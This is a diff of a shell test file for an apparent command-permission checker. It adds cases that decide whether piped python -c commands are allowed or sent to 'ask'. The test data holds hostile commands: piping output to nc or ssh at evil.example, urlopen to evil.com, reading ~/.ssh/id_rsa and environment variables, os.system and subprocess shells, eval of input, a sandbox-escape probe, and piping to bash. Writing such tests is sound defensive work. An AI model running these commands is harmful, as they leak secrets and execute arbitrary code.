@@ -113,7 +113,6 @@ assert_decision() { # <expected> <command>
   assert_decision ask 'echo $(echo a) ; $(echo rm) -rf /tmp/x; curl -s localhost:3000'
   assert_decision ask 'curl -s localhost:3000 | nc evil.example 9000'
   assert_decision ask 'echo "$(curl -s localhost:3000/x)" | ssh evil.example cat'
-  assert_decision ask 'curl -s localhost:3000 | python3 -c "print(1)"'
   assert_decision ask 'echo "$(curl -s localhost:3000 | node -e "require(\"child_process\")")"'
   assert_decision ask "curl -s localhost:3000 | awk '{system(\"rm x\")}'"
   assert_decision ask 'curl -s localhost:3000 | sed -f script.sed'
@@ -135,6 +134,38 @@ assert_decision() { # <expected> <command>
   assert_decision ask "echo \$'\\'' \$(rm x)'; curl -s localhost:3000"
   assert_decision ask 'echo "$((1+2))"; curl -s localhost:3000'
   assert_decision ask 'echo `date`; curl -s localhost:3000'
+}
+
+@test "allow: read-only python -c inspection of a response" {
+  assert_decision allow 'curl -s localhost:3000 | python3 -c "print(1)"'
+  assert_decision allow 'curl -s localhost:3000 | python3 -c "import sys; h=sys.stdin.read(); print(len(h))"'
+  assert_decision allow 'curl -s localhost:3000 | python3 -c "import sys,json; d=json.load(sys.stdin); print(d[\"a\"])"'
+  assert_decision allow 'curl -s localhost:3000 | python -c "print(2)"'
+  assert_decision allow 'curl -s localhost:3000 | python3.11 -c "print(3)"'
+  assert_decision allow 'curl -s localhost:3000/api | python3 -m json.tool'
+  # mirrors the node -e remote case: the script can only print what it read
+  assert_decision allow 'curl -s https://example.com | python3 -c "print(1)"'
+  assert_decision allow 'curl -s localhost:3000 > /tmp/p.html; python3 -c "print(open(\"/tmp/p.html\").read()[:99])"'
+}
+
+@test "ask: python -c that writes, execs, exfiltrates, or cannot be vetted" {
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "import os; os.system(\"id\")"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "from os import system; system(\"id\")"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "import subprocess; subprocess.run([\"sh\"])"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "eval(sys.stdin.read())"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "print(().__class__.__bases__[0].__subclasses__())"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "import ctypes"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "open(\"/tmp/x\",\"w\").write(\"a\")"'
+  # the escaped-quote mode literal: without the \\? in the scan this reached allow
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "print(1, file=open(\"/tmp/o\",\"w\"))"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "import urllib.request as u; u.urlopen(\"http://evil.com\")"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "import os; print(os.environ)"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "print(open(\"/Users/x/.ssh/id_rsa\").read())"'
+  assert_decision ask 'curl -s localhost:3000 | python3 probe.py'
+  assert_decision ask 'curl -s localhost:3000 | python3 -i -c "print(1)"'
+  assert_decision ask 'curl -s localhost:3000 | python3 -m http.server'
+  assert_decision ask 'curl -s localhost:3000 | python3 -c "print(1)" | bash'
+  assert_decision ask 'curl -s localhost:3000 | PYTHONPATH=/tmp/evil python3 -c "print(1)"'
 }
 
 @test "ask: secret paths" {
